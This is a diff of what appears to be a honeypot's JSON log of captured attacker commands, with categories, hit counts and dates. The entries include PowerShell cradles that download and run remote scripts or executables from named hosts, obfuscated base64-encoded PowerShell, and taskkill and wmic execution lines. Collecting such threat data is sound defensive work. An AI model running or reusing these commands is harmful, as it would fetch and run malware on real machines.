@@ -6319,7 +6319,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
       "category": "download",
-      "times_seen": 443,
+      "times_seen": 447,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-28",
@@ -6328,7 +6328,7 @@
     {
       "command": "taskkill /F /IM powershell.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM pinetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM inetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM px.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM runtime-guard.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM PcaSvcdu6o.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM SyncHost.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM iis.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM mshta.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM wscript.exe \u003enul 2\u003e\u00261",
       "category": "execution",
-      "times_seen": 323,
+      "times_seen": 329,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-28",
@@ -6337,7 +6337,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\cp.txt 2\u003enul",
       "category": "discovery",
-      "times_seen": 284,
+      "times_seen": 292,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-28",
@@ -6346,7 +6346,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\sw.txt 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 240,
+      "times_seen": 247,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-28",
@@ -6670,7 +6670,7 @@
     {
       "command": "whoami",
       "category": "discovery",
-      "times_seen": 92,
+      "times_seen": 94,
       "distinct_sources": 21,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-28",
@@ -6706,7 +6706,7 @@
     {
       "command": "wmic process get name,commandline /format:list \u003e \"%TEMP%\\pg_cl.txt\" 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 54,
+      "times_seen": 55,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-28",
@@ -6715,9 +6715,18 @@
     {
       "command": "wmic process where \"name='cmd.exe' and commandline like '%w%.cmd%'\" call terminate \u003enul 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 54,
+      "times_seen": 55,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_80 https://sync.showopenai.com \u003choneypot\u003e:80",
+      "category": "download",
+      "times_seen": 50,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
       "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
@@ -6773,15 +6782,6 @@
       "distinct_sources": 6,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_80 https://sync.showopenai.com \u003choneypot\u003e:80",
-      "category": "download",
-      "times_seen": 46,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
@@ -6970,6 +6970,15 @@
       "times_seen": 19,
       "distinct_sources": 5,
       "first_seen": "2026-12-19",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -Command \"(New-Object Net.WebClient).DownloadFile('http://91.92.47.16/win.exe','C:\\Windows\\Temp\\wq3.exe'); Start-Process 'C:\\Windows\\Temp\\wq3.exe'\"",
+      "category": "download",
+      "times_seen": 19,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
@@ -12194,15 +12203,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "powershell -nop -w hidden -Command \"(New-Object Net.WebClient).DownloadFile('http://91.92.47.16/win.exe','C:\\Windows\\Temp\\wq3.exe'); Start-Process 'C:\\Windows\\Temp\\wq3.exe'\"",
-      "category": "download",
-      "times_seen": 17,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
       "command": "echo 0GkCAHxqAgBwMQYAvGoCAHBtAgDMRwYAcG0CANp0AgCwRwYA3HQCAN92AgDERQYA4HYCAOl4AgDERQYA7HgCAO96AgDERQYA8HoCAPl8AgDERQYA/HwCAP9+AgDERQYAAH8CAAmBAgDERQYAAIICAKqCAgC8OgYArIICAGmDAgC8OgYAiIUCADiGAgC8OgYAOIYCAPuGAgC8OgYAIIgCADyJAgBARgYAPIkCAFiKAgDURgYAxIoCAFGLAgDcRQYAVIsCAOKLAgDcRQYA5IsCAGWPAgDERQYAaI8CACWSAgDERQYAKJICAOKUAgDERQYA5JQCAKiXAgDERQYAqJcCAC+ZAgAUGQYAMJkCAN2aAgAUGQYA4JoCAI2cAgAUGQYAkJwCAMihAgDwRQYAyKECAMSnAgBkRgYAxKcCADmtAgAQRwYAuK0CACuuAgDkGAYALK4CAIWwAgAwRgYAiLACAAKzAgDARgYABLMCANazAgCgGAYA2LMCAJy0AgCQRAYAnLQCAFK1AgCgGAYAVLUCAO21AgDcGAYA8LUCAIq2AgD0PwYAjLYCAEy3AgCgRgYAULcCAMa3AgD0PwYAyLcCAGO4AgD4GAYAZLgCAAm5AgD4RgYADLkCANu5AgBQGgYA3LkCAL26AgBQGgYAwLoCAOS7AgBkRQYA5LsCAAi9AgBkRQYACL0CAMu+AgCoRQYAzL4CACXBAgB0RQYAKMECADnCAgCURQYAPMICALbCAgAISAYAuMICAF3DAgD4RwY",
       "category": "other",
       "times_seen": 16,
@@ -12977,6 +12977,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAHUAbgBjAD0AJwBcAFwARABFAE4ALQBGAFMALQAwADEAXABBAGMAYwBvAHUAbgB0AHMAJwAKACYAIABuAGUAdAAgAHUAcwBlACAAJAB1AG4AYwAgAC",
+      "category": "other",
+      "times_seen": 16,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
       "command": "set /a 467*313\u0026whoami",
       "category": "discovery",
       "times_seen": 16,
@@ -13670,21 +13679,21 @@
       "answered_by": "canned"
     },
     {
+      "command": "powershell -NoProfile -EncodedCommand JABiAD0AWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKAAnAEoARQBWAHkAYwBtADkAeQBRAFcATgAwAGEAVwA5AHUAVQBIAEoAbABaAG0AVgB5AFoAVwA1AGoAWgBUADAAbgBRADIAOQB1AGQARwBsAHUAZABXAFUAbgBDAG",
+      "category": "other",
+      "times_seen": 14,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell.exe -NoP -NonI -EP Bypass -Command \"\u0026([ScriptBlock]::Create([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('\u003cbase64 blob\u003e'))))\"",
       "category": "other",
       "times_seen": 14,
       "distinct_sources": 3,
       "first_seen": "2026-12-20",
       "last_seen": "2026-12-23",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -NoProfile -EncodedCommand JABiAD0AWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKAAnAEoARQBWAHkAYwBtADkAeQBRAFcATgAwAGEAVwA5AHUAVQBIAEoAbABaAG0AVgB5AFoAVwA1AGoAWgBUADAAbgBRADIAOQB1AGQARwBsAHUAZABXAFUAbgBDAG",
-      "category": "other",
-      "times_seen": 13,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -14142,6 +14151,24 @@
       "category": "discovery",
       "times_seen": 7,
       "distinct_sources": 2,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgB0AHIAeQAgAHsACgAgACAAJABiAD0AWwBJAE8ALgBGAGkAbABlAF0AOgA6AFIAZQBhAGQAQQBsAGwAQgB5AHQAZQBzACgAJwBDADoAXABVAHMAZQByAH",
+      "category": "other",
+      "times_seen": 7,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgBBAGQAZAAtAFQAeQBwAGUAIAAtAEEAcwBzAGUAbQBiAGwAeQBOAGEAbQBlACAAUwB5AHMAdABlAG0ALgBEAGEAdABhAAoAdAByAHkAIAB7AAoAIAAgAC",
+      "category": "other",
+      "times_seen": 7,
+      "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-28",
       "answered_by": "canned"
@@ -16109,6 +16136,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAGIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABCAHkAdABlAHMAKAAnAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAF",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAGIAYQBzAGUAPQAnAEwARABBAFAAOgAvAC8AZABlAG4ALQBkAGMALQAwADEALg\u003choneypot\u003eC8ARABDAD",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAGMAdQA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFMAeQBzAHQAZQBtADMAMgBcAGMAdQByAGwALgBlAHgAZQAnAAoAJABvACAAPQAgACYAIAAkAG",
       "category": "other",
       "times_seen": 4,
@@ -16127,12 +16172,12 @@
       "answered_by": "canned"
     },
     {
-      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgBBAGQAZAAtAFQAeQBwAGUAIAAtAEEAcwBzAGUAbQBiAGwAeQBOAGEAbQBlACAAUwB5AHMAdABlAG0ALgBEAGEAdABhAAoAdAByAHkAIAB7AAoAIAAgAC",
+      "command": "powershell -NoProfile -EncodedCommand JABiAD0AWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKAAnAFAAQwBWAEEASQBGAEIAaABaADIAVQBnAFQARwBGAHUAWgAzAFYAaABaADIAVQA5AEkAawBNAGoASQBpAEIARgBiAG0ARgBpAGIARwBWAFQAWgBYAE4AegBhAF",
       "category": "other",
       "times_seen": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
@@ -18188,21 +18233,21 @@
       "answered_by": "canned"
     },
     {
-      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAGIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABCAHkAdABlAHMAKAAnAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAF",
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAHIAPQBJAG4AdgBvAGsAZQAtAFcAZQBiAFIAZQBxAHUAZQBzAHQAIAAtAFUAcgBpACAAJwBoAHQAdABwADoALwAvAGQAZQBuAC0AdgBiAHIALQAwAD",
       "category": "other",
       "times_seen": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
-      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAGIAYQBzAGUAPQAnAEwARABBAFAAOgAvAC8AZABlAG4ALQBkAGMALQAwADEALg\u003choneypot\u003eC8ARABDAD",
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAHUAbgBjAD0AJwBcAFwARABFAE4ALQBTAFEATAAtADAAMQBcAEIAYQBjAGsAdQBwACcACgAmACAAbgBlAHQAIAB1AHMAZQAgACQAdQBuAGMAIAAvAG",
       "category": "other",
       "times_seen": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
@@ -18224,12 +18269,21 @@
       "answered_by": "canned"
     },
     {
-      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgB0AHIAeQAgAHsACgAgACAAJABiAD0AWwBJAE8ALgBGAGkAbABlAF0AOgA6AFIAZQBhAGQAQQBsAGwAQgB5AHQAZQBzACgAJwBDADoAXABVAHMAZQByAH",
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgB0AHIAeQAgAHsACgAgACAAJAByAGUAcQA9AFsATgBlAHQALgBIAHQAdABwAFcAZQBiAFIAZQBxAHUAZQBzAHQAXQA6ADoAQwByAGUAYQB0AGUAKAAnAG",
       "category": "other",
       "times_seen": 3,
       "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgBmAG8AcgBlAGEAYwBoACgAJABpAHQAIABpAG4AIABAACgAQAAoACcAaAB0AHQAcAA6AC8ALwBkAGUAbgAtAHYAYgByAC0AMAAxADoAOQAzADkAMgAvAC",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
@@ -18692,6 +18746,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w4dfe7.cmd\"",
+      "category": "execution",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w4f842.cmd\"",
       "category": "execution",
       "times_seen": 2,
@@ -18837,6 +18900,15 @@
     },
     {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w77de0.cmd\"",
+      "category": "execution",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w788da.cmd\"",
       "category": "execution",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -73304,6 +73376,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo hi",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo http://my.robifirex.com/sys/abc.txt \u003e C:\\Windows\\Temp\\sources.txt",
       "category": "download",
       "times_seen": 2,
@@ -76490,6 +76571,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "ping -n 1 -w 2000 nginx-forwarding-production.up.railway.app",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell (Get-CimInstance Win32_ComputerSystem).Domain",
       "category": "other",
       "times_seen": 2,
@@ -76598,15 +76688,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAHIAPQBJAG4AdgBvAGsAZQAtAFcAZQBiAFIAZQBxAHUAZQBzAHQAIAAtAFUAcgBpACAAJwBoAHQAdABwADoALwAvAGQAZQBuAC0AdgBiAHIALQAwAD",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
       "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAHIAbwBvAHQAPQAnAFwAXABkAGUAbgAtAGQAYwAtADAAMQAu\u003choneypot\u003eGwAXABTAFkAUwBWAE8ATABcAG",
       "category": "other",
       "times_seen": 2,
@@ -76631,6 +76712,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAHUAPQAn\u003choneypot\u003eEUAXABjAG8AdQByAHQAbgBlAHkAYgAnADsAIAAkAHAAPQAnAEoAYQBzAG0AaQBuAGUASQBnAHUAYQBuAG",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
@@ -76697,6 +76787,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgBbAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBTAGUAcgB2AGkAYwBlAFAAbwBpAG4AdABNAGEAbgBhAGcAZQByAF0AOgA6AFMAZQByAHYAZQByAEMAZQByAH",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgBmAG8AcgBlAGEAYwBoACgAJABoACAAaQBuACAAQAAoACcARABFAE4ALQBEAEMALQAwADEAJwAsACcARABFAE4ALQBEAEMALQAwADIAJwAsACcARABFAE",
       "category": "other",
       "times_seen": 2,
@@ -76743,15 +76842,6 @@
     },
     {
       "command": "powershell -NoProfile -EncodedCommand JABiAD0AWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKAAnAFAAQwBWAEEASQBGAEIAaABaADIAVQBnAFQARwBGAHUAWgAzAFYAaABaADIAVQA5AEkAawBNAGoASQBpAEEAbABQAGcAbwA4AEoAUwBCAFMAWgBYAE4AdwBiAD",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -NoProfile -EncodedCommand JABiAD0AWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKAAnAFAAQwBWAEEASQBGAEIAaABaADIAVQBnAFQARwBGAHUAWgAzAFYAaABaADIAVQA5AEkAawBNAGoASQBpAEIARgBiAG0ARgBpAGIARwBWAFQAWgBYAE4AegBhAF",
       "category": "other",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -76829,6 +76919,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -ep Bypass -noni -o Text -enc JABQAHIAbwBnAHIAZQBzAHMAUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAIAAkAHAAIAA9ACAARwBlAHQALQBQAHIAbwBjAGUAcwBzACAALQBOAGEAbQBlACAAJwB4AGcAJwAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAgAHwAIABTAGUAbABlAGMAdAAtAE8AYgBqAGUAYwB0ACAALQBGAGkAcgBzAHQAIAAxADsAIABpAGYAIAAoACQAcAApACAAewAgACcAUABJAEQAOgAnACAAKwAgACQAcAAuAEkAZAAgAH0A",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
@@ -77477,6 +77576,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /f /im w14a91.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /f /im w172a1.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
@@ -78461,7 +78578,7 @@
       "answered_by": "canned"
     },
     {
-      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w4dfe7.cmd\"",
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w4f0f9.cmd\"",
       "category": "execution",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -78494,6 +78611,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w53182.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
@@ -78639,15 +78765,6 @@
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
       "answered_by": "llm"
-    },
-    {
-      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w788da.cmd\"",
-      "category": "execution",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
     },
     {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w7c77d.cmd\"",
@@ -78974,6 +79091,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wb7a1b.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wb7d68.cmd\"",
       "category": "execution",
       "times_seen": 1,
@@ -79118,6 +79244,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wd1032.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wd23d4.cmd\"",
       "category": "execution",
       "times_seen": 1,
@@ -79137,6 +79272,15 @@
     },
     {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wd5289.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wdb951.cmd\"",
       "category": "execution",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -79206,6 +79350,15 @@
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
       "answered_by": "llm"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wef03f.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-28",
+      "answered_by": "canned"
     },
     {
